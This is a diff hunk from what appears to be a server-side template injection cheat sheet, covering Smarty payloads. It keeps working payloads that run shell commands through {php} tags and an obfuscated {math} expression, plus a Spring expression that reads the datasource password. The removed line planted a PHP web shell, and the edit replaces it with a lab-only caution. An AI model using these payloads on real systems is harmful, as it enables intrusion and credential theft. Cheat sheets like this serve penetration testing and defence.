@@ -281,7 +281,8 @@ Spring bean access: `@environment.getProperty('spring.datasource.password')`.
 ```php
 {$smarty.version}                           # Version disclosure
 {php}echo shell_exec('id');{/php}           # If {php} tags enabled (legacy)
-{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php system($_GET['cmd']); ?>",self::clearConfig())}
+# Smarty_Internal_Write_File::writeFile can write arbitrary files. Lab only; never overwrite $SCRIPT_NAME
+# or other live files. Prove the primitive with a uniquely named marker file and remove it afterwards.
 {math equation="(\"\\x73\\x79\\x73\\x74\\x65\\x6d\")(\"id\")"}
 ```
 
